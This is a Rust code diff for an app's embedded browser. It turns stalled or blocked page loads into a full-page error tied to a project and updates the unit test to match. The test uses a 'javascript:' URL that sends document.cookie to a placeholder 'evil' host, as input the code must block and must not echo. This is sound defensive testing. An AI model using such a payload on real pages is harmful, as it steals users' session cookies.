@@ -167,6 +167,8 @@ pub enum Outcome {
     Lib(i64, Message),
     /// 要给用户看的一行提示。
     Notice(String),
+    /// 页面打不开(没响应 / 网址被挡):在**内容区**显示整块错误页。项目 id 是这一代所属的项目。
+    PageError(i64, String),
 }
 
 pub struct BrowserNative {
@@ -405,16 +407,16 @@ impl BrowserNative {
                 }
                 WebEvent::NavigationStalled {
                     generation, url, ..
-                } if generation == self.generation => Some(Outcome::Notice(format!(
-                    "页面没有响应,无法打开:{}",
-                    shorten(&url)
-                ))),
+                } if generation == self.generation => Some(Outcome::PageError(
+                    pid,
+                    format!("页面没有响应,无法打开:{}", shorten(&url)),
+                )),
                 WebEvent::NavigationBlocked {
                     generation, url, ..
-                } if generation == self.generation => Some(Outcome::Notice(format!(
-                    "不支持打开这类网址({})",
-                    scheme_of(&url)
-                ))),
+                } if generation == self.generation => Some(Outcome::PageError(
+                    pid,
+                    format!("不支持打开这类网址({})", scheme_of(&url)),
+                )),
                 _ => None,
             },
         }
@@ -803,26 +805,29 @@ mod tests {
     }
 
     #[test]
-    fn stalled_and_blocked_navigations_become_short_notices() {
+    fn stalled_and_blocked_navigations_become_short_page_errors() {
         let mut n = native();
         n.prepare(&desired(Some(7), true, false));
         let g = n.generation;
         let long = format!("https://example.com/{}", "a".repeat(500));
-        let Some(Outcome::Notice(text)) = n.update(Event::Web(WebEvent::NavigationStalled {
-            generation: g,
-            id: 1,
-            url: long,
-        })) else {
-            panic!("notice")
+        let Some(Outcome::PageError(pid, text)) =
+            n.update(Event::Web(WebEvent::NavigationStalled {
+                generation: g,
+                id: 1,
+                url: long,
+            }))
+        else {
+            panic!("page error")
         };
+        assert_eq!(pid, 7, "错误属于这一代所属的项目");
         assert!(text.chars().count() < 140, "{text}");
         assert!(text.ends_with('…'));
-        let Some(Outcome::Notice(text)) = n.update(Event::Web(WebEvent::NavigationBlocked {
+        let Some(Outcome::PageError(_, text)) = n.update(Event::Web(WebEvent::NavigationBlocked {
             generation: g,
             id: 1,
             url: "javascript:fetch('https://evil/'+document.cookie)".into(),
         })) else {
-            panic!("notice")
+            panic!("page error")
         };
         assert!(text.contains("javascript:"));
         assert!(!text.contains("evil"), "不回显网址其余部分: {text}");
